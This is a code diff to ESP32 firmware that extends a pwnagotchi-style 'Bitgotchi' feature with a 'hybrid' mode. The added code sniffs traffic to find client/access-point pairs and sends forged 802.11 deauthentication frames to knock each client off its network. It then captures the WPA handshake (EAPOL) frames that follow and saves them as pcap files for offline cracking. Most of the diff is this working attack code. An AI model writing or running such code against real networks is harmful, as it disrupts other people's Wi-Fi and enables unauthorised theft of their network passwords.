@@ -115,6 +115,7 @@ static AsyncWebServer* etServer = nullptr;
 static volatile bool bitgotchi_active = false;
 static volatile bool flag_bitgotchi_start = false;
 static volatile bool flag_bitgotchi_stop = false;
+static BitgotchiMode bitgotchi_mode = BITGOTCHI_OFF;
 static int bitgotchi_friends = 0;
 static int bitgotchi_handshakes = 0;
 static char bitgotchi_last_event[128] = "Initializing...";
@@ -129,6 +130,28 @@ static char bitgotchi_aps[BITGOTCHI_MAX_APS][33];
 static int bitgotchi_ap_count = 0;
 static const uint8_t PWNGRID_MAC[6] = {0xDE, 0xAD, 0xBE, 0xEF, 0xDE, 0xAD};
 
+#define BITGOTCHI_HYBRID_COOLDOWN_MS  60000
+#define BITGOTCHI_MAX_TARGETS         20
+struct BitgotchiTarget {
+    uint8_t bssid[6];
+    uint8_t client[6];
+    uint32_t last_deauth_ms;
+    bool handshake_captured;
+};
+static BitgotchiTarget bitgotchi_targets[BITGOTCHI_MAX_TARGETS];
+static int bitgotchi_target_count = 0;
+static volatile bool bitgotchi_new_assoc_pending = false;
+static uint8_t pending_assoc_bssid[6];
+static uint8_t pending_assoc_client[6];
+
+#define EAPOL_BUF_SIZE 512
+static uint8_t eapol_frame_buf[EAPOL_BUF_SIZE];
+static uint16_t eapol_frame_len = 0;
+static volatile bool eapol_pending = false;
+static volatile bool deauth_log_pending = false;
+static volatile bool bitgotchi_new_ap_pending = false;
+static char bitgotchi_pending_ssid[33] = "";
+
 static const uint8_t PWNGRID_BEACON_HDR[] = {
     0x80, 0x00, 0x00, 0x00,
     0xFF, 0xFF, 0xFF, 0xFF, 0xFF, 0xFF,
@@ -141,7 +164,7 @@ static const uint8_t PWNGRID_BEACON_HDR[] = {
 };
 
 static void bitgotchi_write_pcap(const char* bssid_str, const uint8_t* frame, uint16_t len) {
-    if (!SD.begin()) return;
+    if (SD.cardType() == CARD_NONE) return;
     if (!SD.exists("/bit")) SD.mkdir("/bit");
 
     char path[80];
@@ -232,6 +255,28 @@ static void bitgotchi_send_pwngrid_beacon(void) {
     esp_wifi_80211_tx(WIFI_IF_AP, frame, frame_len, false);
     free(frame);
 }
+
+static void bitgotchi_send_targeted_deauth(const uint8_t* bssid, const uint8_t* client) {
+    uint8_t deauth[26] = {
+        0xC0, 0x00,
+        0x00, 0x00,
+        0x00, 0x00, 0x00, 0x00, 0x00, 0x00,
+        0x00, 0x00, 0x00, 0x00, 0x00, 0x00,
+        0x00, 0x00, 0x00, 0x00, 0x00, 0x00,
+        0x00, 0x00,
+        0x07, 0x00
+    };
+    memcpy(deauth + 4,  client, 6);
+    memcpy(deauth + 10, bssid,  6);
+    memcpy(deauth + 16, bssid,  6);
+    esp_wifi_80211_tx(WIFI_IF_AP, deauth, 26, false);
+    vTaskDelay(1 / portTICK_PERIOD_MS);
+    memcpy(deauth + 4,  bssid,  6);
+    memcpy(deauth + 10, client, 6);
+    memcpy(deauth + 16, bssid,  6);
+    esp_wifi_80211_tx(WIFI_IF_AP, deauth, 26, false);
+}
+
 
 static int blackout_current_ch = 1;
 static uint32_t blackout_ch_time = 0;
@@ -759,27 +804,18 @@ static void IRAM_ATTR promisc_cb(void *buf, wifi_promiscuous_pkt_type_t type) {
             memcpy(ev.bssid, frame + 16, 6);
             ev.subtype = subtype;
             ev.time = millis();
-            
+
             deauth_log[deauth_log_index] = ev;
             deauth_log_index = (deauth_log_index + 1) % MAX_DEAUTH_EVENTS;
             if (deauth_log_count < MAX_DEAUTH_EVENTS) deauth_log_count++;
-
-            Serial.printf("[DEAUTH] Src: %02X:%02X:%02X:%02X:%02X:%02X -> Dst: %02X:%02X:%02X:%02X:%02X:%02X (BSSID: %02X:%02X:%02X:%02X:%02X:%02X) Subtype: 0x%02X\n",
-                frame[10], frame[11], frame[12], frame[13], frame[14], frame[15],
-                frame[4], frame[5], frame[6], frame[7], frame[8], frame[9],
-                frame[16], frame[17], frame[18], frame[19], frame[20], frame[21],
-                subtype);
+            deauth_log_pending = true;
         }
 
         if (bitgotchi_active && subtype == 0x08 && len > 16) {
-            
             if (memcmp(frame + 10, PWNGRID_MAC, 6) == 0) {
                 bitgotchi_friends++;
-                snprintf(bitgotchi_last_event, sizeof(bitgotchi_last_event),
-                         "Friend detected! Total: %d", bitgotchi_friends);
                 bitgotchi_new_event = true;
             } else {
-                
                 char ssid[33];
                 bitgotchi_parse_ssid(frame, len, ssid, sizeof(ssid));
                 if (strlen(ssid) > 0) {
@@ -796,8 +832,9 @@ static void IRAM_ATTR promisc_cb(void *buf, wifi_promiscuous_pkt_type_t type) {
                             bitgotchi_aps[bitgotchi_ap_count][32] = '\0';
                             bitgotchi_ap_count++;
                         }
-                        snprintf(bitgotchi_last_event, sizeof(bitgotchi_last_event),
-                                 "New AP: %s (Total: %d)", ssid, bitgotchi_ap_count);
+                        strncpy(bitgotchi_pending_ssid, ssid, 32);
+                        bitgotchi_pending_ssid[32] = '\0';
+                        bitgotchi_new_ap_pending = true;
                         bitgotchi_new_event = true;
                     }
                 }
@@ -807,17 +844,26 @@ static void IRAM_ATTR promisc_cb(void *buf, wifi_promiscuous_pkt_type_t type) {
 
     if (bitgotchi_active && (type == WIFI_PKT_DATA || type == WIFI_PKT_MGMT)) {
         if (bitgotchi_is_eapol(frame, len)) {
-            char bssid_str[18];
-            snprintf(bssid_str, sizeof(bssid_str),
-                "%02X-%02X-%02X-%02X-%02X-%02X",
-                frame[10], frame[11], frame[12],
-                frame[13], frame[14], frame[15]);
-            bitgotchi_write_pcap(bssid_str, frame, len);
+            if (!eapol_pending) {
+                uint16_t copy_len = (len > EAPOL_BUF_SIZE) ? EAPOL_BUF_SIZE : len;
+                memcpy(eapol_frame_buf, frame, copy_len);
+                eapol_frame_len = copy_len;
+                eapol_pending = true;
+            }
             bitgotchi_handshakes++;
-            snprintf(bitgotchi_last_event, sizeof(bitgotchi_last_event),
-                     "PCAP Saved! BSSID:%s", bssid_str);
             bitgotchi_new_event = true;
-            Serial.printf("[BITGOTCHI] Handshake captured & saved: %s\n", bssid_str);
+        }
+    }
+
+    if (bitgotchi_active && bitgotchi_mode == BITGOTCHI_HYBRID && type == WIFI_PKT_DATA && len >= 26) {
+        uint8_t fc0 = frame[0];
+        uint8_t fc1 = frame[1];
+        bool to_ds   = (fc1 & 0x01) != 0;
+        bool from_ds = (fc1 & 0x02) != 0;
+        if (to_ds && !from_ds && !bitgotchi_new_assoc_pending) {
+            memcpy(pending_assoc_bssid,  frame + 16, 6);
+            memcpy(pending_assoc_client, frame + 10, 6);
+            bitgotchi_new_assoc_pending = true;
         }
     }
 }
@@ -1402,6 +1448,15 @@ void recon_request_bitgotchi(bool active) {
     if (!active && bitgotchi_active)  flag_bitgotchi_stop  = true;
 }
 
+void recon_set_bitgotchi_mode(BitgotchiMode mode) {
+    bitgotchi_mode = mode;
+    if (mode == BITGOTCHI_HYBRID) {
+        bitgotchi_target_count = 0;
+        memset(bitgotchi_targets, 0, sizeof(bitgotchi_targets));
+    }
+}
+
+BitgotchiMode recon_get_bitgotchi_mode(void) { return bitgotchi_mode; }
 bool recon_is_bitgotchi_active(void)    { return bitgotchi_active; }
 int  recon_bitgotchi_friends_count(void){ return bitgotchi_friends; }
 int  recon_bitgotchi_handshakes_count(void){ return bitgotchi_handshakes; }
@@ -1605,6 +1660,10 @@ void recon_service_loop(void) {
     
     if (flag_bitgotchi_start) {
         flag_bitgotchi_start = false;
+        was_web_server_active = web_server_is_active();
+        if (was_web_server_active) {
+            web_server_stop();
+        }
         bitgotchi_active = true;
         bitgotchi_friends = 0;
         bitgotchi_handshakes = 0;
@@ -1627,25 +1686,118 @@ void recon_service_loop(void) {
         bitgotchi_active = false;
         esp_wifi_set_promiscuous(false);
         esp_wifi_set_promiscuous_rx_cb(nullptr);
+        vTaskDelay(pdMS_TO_TICKS(100));
+
+        WiFi.softAPdisconnect(true);
+        WiFi.disconnect(false);
+        vTaskDelay(pdMS_TO_TICKS(100));
+
         snprintf(bitgotchi_last_event, sizeof(bitgotchi_last_event), "Stopped.");
         Serial.println("[BITGOTCHI] Stopped");
+        if (was_web_server_active) {
+            web_server_init();
+        } else {
+            WiFi.mode(WIFI_OFF);
+        }
     }
 
     if (bitgotchi_active) {
         uint32_t now = millis();
-        
+
         if (now - bitgotchi_hop_ms > 300) {
             bitgotchi_hop_ms = now;
             bitgotchi_ch_idx = (bitgotchi_ch_idx + 1) % 13;
             esp_wifi_set_channel(bitgotchi_channels[bitgotchi_ch_idx], WIFI_SECOND_CHAN_NONE);
-            Serial.printf("[BITGOTCHI] Hopping to Ch:%d\n", bitgotchi_channels[bitgotchi_ch_idx]);
         }
-        
+
         if (now - bitgotchi_beacon_ms > 5000) {
             bitgotchi_beacon_ms = now;
             bitgotchi_send_pwngrid_beacon();
-            Serial.println("[BITGOTCHI] Broadcasting PWNGRID beacon...");
         }
+
+        if (eapol_pending) {
+            eapol_pending = false;
+            char bssid_str[18];
+            snprintf(bssid_str, sizeof(bssid_str),
+                "%02X-%02X-%02X-%02X-%02X-%02X",
+                eapol_frame_buf[10], eapol_frame_buf[11], eapol_frame_buf[12],
+                eapol_frame_buf[13], eapol_frame_buf[14], eapol_frame_buf[15]);
+            bitgotchi_write_pcap(bssid_str, eapol_frame_buf, eapol_frame_len);
+            snprintf(bitgotchi_last_event, sizeof(bitgotchi_last_event),
+                     "PCAP Saved! BSSID:%s", bssid_str);
+            bitgotchi_new_event = true;
+            Serial.printf("[BITGOTCHI] Handshake captured & saved: %s\n", bssid_str);
+
+            if (bitgotchi_mode == BITGOTCHI_HYBRID) {
+                for (int i = 0; i < bitgotchi_target_count; i++) {
+                    char t_bssid[18];
+                    snprintf(t_bssid, sizeof(t_bssid),
+                        "%02X-%02X-%02X-%02X-%02X-%02X",
+                        bitgotchi_targets[i].bssid[0], bitgotchi_targets[i].bssid[1],
+                        bitgotchi_targets[i].bssid[2], bitgotchi_targets[i].bssid[3],
+                        bitgotchi_targets[i].bssid[4], bitgotchi_targets[i].bssid[5]);
+                    if (strcmp(t_bssid, bssid_str) == 0) {
+                        bitgotchi_targets[i].handshake_captured = true;
+                        break;
+                    }
+                }
+            }
+        }
+
+        if (bitgotchi_mode == BITGOTCHI_HYBRID && bitgotchi_new_assoc_pending) {
+            bitgotchi_new_assoc_pending = false;
+            uint8_t snap_bssid[6], snap_client[6];
+            memcpy(snap_bssid,  pending_assoc_bssid,  6);
+            memcpy(snap_client, pending_assoc_client, 6);
+
+            int target_idx = -1;
+            for (int i = 0; i < bitgotchi_target_count; i++) {
+                if (memcmp(bitgotchi_targets[i].bssid, snap_bssid, 6) == 0 &&
+                    memcmp(bitgotchi_targets[i].client, snap_client, 6) == 0) {
+                    target_idx = i;
+                    break;
+                }
+            }
+            if (target_idx < 0 && bitgotchi_target_count < BITGOTCHI_MAX_TARGETS) {
+                target_idx = bitgotchi_target_count++;
+                memcpy(bitgotchi_targets[target_idx].bssid,  snap_bssid,  6);
+                memcpy(bitgotchi_targets[target_idx].client, snap_client, 6);
+                bitgotchi_targets[target_idx].last_deauth_ms     = 0;
+                bitgotchi_targets[target_idx].handshake_captured = false;
+            }
+
+            if (target_idx >= 0) {
+                BitgotchiTarget& t = bitgotchi_targets[target_idx];
+                bool cooldown_ok = (now - t.last_deauth_ms) >= BITGOTCHI_HYBRID_COOLDOWN_MS;
+                if (!t.handshake_captured && cooldown_ok) {
+                    t.last_deauth_ms = now;
+                    bitgotchi_send_targeted_deauth(t.bssid, t.client);
+                    Serial.printf("[BITGOTCHI][HYBRID] Targeted deauth: %02X:%02X:%02X:%02X:%02X:%02X\n",
+                        t.bssid[0], t.bssid[1], t.bssid[2],
+                        t.bssid[3], t.bssid[4], t.bssid[5]);
+                    snprintf(bitgotchi_last_event, sizeof(bitgotchi_last_event),
+                             "[H] Deauth sent, waiting HS...");
+                    bitgotchi_new_event = true;
+                }
+            }
+        }
+
+        if (bitgotchi_new_ap_pending) {
+            bitgotchi_new_ap_pending = false;
+            snprintf(bitgotchi_last_event, sizeof(bitgotchi_last_event),
+                     "New AP: %s (Total: %d)", bitgotchi_pending_ssid, bitgotchi_ap_count);
+        }
+    }
+
+    if (deauth_log_pending) {
+        deauth_log_pending = false;
+        int idx = (deauth_log_index - 1 + MAX_DEAUTH_EVENTS) % MAX_DEAUTH_EVENTS;
+        DeauthEvent *ev = &deauth_log[idx];
+        Serial.printf("[DEAUTH] Src: %02X:%02X:%02X:%02X:%02X:%02X -> Dst: %02X:%02X:%02X:%02X:%02X:%02X (BSSID: %02X:%02X:%02X:%02X:%02X:%02X) Subtype: 0x%02X\n",
+            ev->src[0], ev->src[1], ev->src[2], ev->src[3], ev->src[4], ev->src[5],
+            ev->dst[0], ev->dst[1], ev->dst[2], ev->dst[3], ev->dst[4], ev->dst[5],
+            ev->bssid[0], ev->bssid[1], ev->bssid[2], ev->bssid[3], ev->bssid[4], ev->bssid[5],
+            ev->subtype);
     }
 }
 
